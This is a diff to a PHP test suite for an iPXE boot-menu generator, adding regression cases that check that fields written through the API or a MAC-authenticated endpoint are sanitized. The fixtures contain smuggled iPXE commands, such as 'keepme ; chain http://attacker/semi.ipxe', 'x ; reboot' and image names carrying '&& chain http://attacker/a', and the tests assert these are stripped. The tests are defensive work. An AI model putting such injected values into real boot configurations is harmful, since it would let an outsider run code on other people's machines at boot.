@@ -1100,7 +1100,7 @@ $checks = [
      * generateIpxeItems() emits host and inventory columns as `set` lines,
      * and service/inventory.php authenticates by MAC alone -- so anyone who
      * knows a MAC can write those columns. iPXE separates commands on a
-     * newline and on `&&`/`||`, so an unsanitized value is an
+     * newline and on `&&`/`||`/`;`, so an unsanitized value is an
      * unauthenticated command injection into the boot script of someone
      * else's machine, emitted above the menu where it runs before the user
      * sees anything.
@@ -1121,6 +1121,12 @@ $checks = [
                 'description2' => 'keepme && chain http://attacker/andand.ipxe',
                 'description3' => 'keepme || chain http://attacker/oror.ipxe',
                 'description4' => 'keepme ${boot-url}',
+                'description5' => 'keepme ; chain http://attacker/semi.ipxe',
+                'description6' => 'keepme ;& chain http://attacker/semiand.ipxe',
+                'description8' => 'keepme; and this',
+                'description9' => 'keepme ;${} ; ;| chain http://attacker/many.ipxe',
+                'description7' => 'keepme \\ \\',
+                'description10' => 'keepme ;\\',
             ],
         ],
         'expectLine' => [
@@ -1128,12 +1134,21 @@ $checks = [
             'set description2 keepme',
             'set description3 keepme',
             'set description4 keepme',
+            'set description5 keepme',
+            'set description6 keepme',
+            "\nset description7 keepme\n",
+            "\nset description10 keepme\n",
+            "\nset description8 keepme; and this\n",
+            'set description9 keepme',
         ],
         'refuteLine' => [
             "\nchain http://attacker/newline.ipxe",
             '&& chain http://attacker/andand.ipxe',
             '|| chain http://attacker/oror.ipxe',
             'set description4 keepme ${boot-url}',
+            '; chain http://attacker/semi.ipxe',
+            '; chain http://attacker/semiand.ipxe',
+            '; chain http://attacker/many.ipxe',
         ],
     ],
     /*
@@ -1341,6 +1356,22 @@ $checks = [
         ],
         'expectLine' => [' osid=10 osfamily=windows irqpoll '],
     ],
+    // #4360: the API can write any text in the two type columns.
+    'an image type is one plain word on the kernel line' => [
+        'scenario' => [
+            'request' => ['arch' => 'x86_64', 'platform' => 'bios'],
+            'requestMacs' => ['aa:bb:cc:dd:ee:ff'],
+            'falseTasking' => [
+                'id' => 1,
+                'path' => 'testimage',
+                'format' => 5,
+                'imagetype' => 'x ; reboot',
+                'partitiontype' => 'a && exit',
+            ],
+        ],
+        'expectLine' => [' imgType=xreboot imgPartitionType=aexit '],
+        'refuteLine' => ['; reboot', '&& exit'],
+    ],
     'falseTasking sends an empty family for an image with no OS' => [
         'scenario' => [
             'request' => ['arch' => 'x86_64', 'platform' => 'bios'],
@@ -1464,6 +1495,8 @@ $checks = [
                 ['id' => 7, 'name' => 'Home', 'path' => 'win11'],
                 ['id' => 8, 'name' => 'Pro', 'path' => 'win11'],
                 ['id' => 9, 'name' => 'Old', 'path' => 'return'],
+                ['id' => 10, 'name' => 'Büro && chain http://attacker/a', 'path' => 'x'],
+                ['id' => 11, 'name' => 'Lab ; chain http://attacker/b', 'path' => 'y'],
             ],
         ],
         'expectLine' => [
@@ -1473,8 +1506,11 @@ $checks = [
             ":image8\nset imageID 8\n",
             ":image9\nset imageID 9\n",
             'item return Return to menu',
+            // #4360: a name is text, and keeps its letters.
+            'item image10 Büro',
+            'item image11 Lab',
         ],
-        'refuteLine' => ['item win11', ':win11', 'item return Old', 'Fatal error'],
+        'refuteLine' => ['item win11', ':win11', 'item return Old', 'Fatal error', '&& chain http://attacker', '; chain http://attacker'],
     ],
     'sessionJoin is refused for an unregistered host the menu hides it from' => [
         'scenario' => [
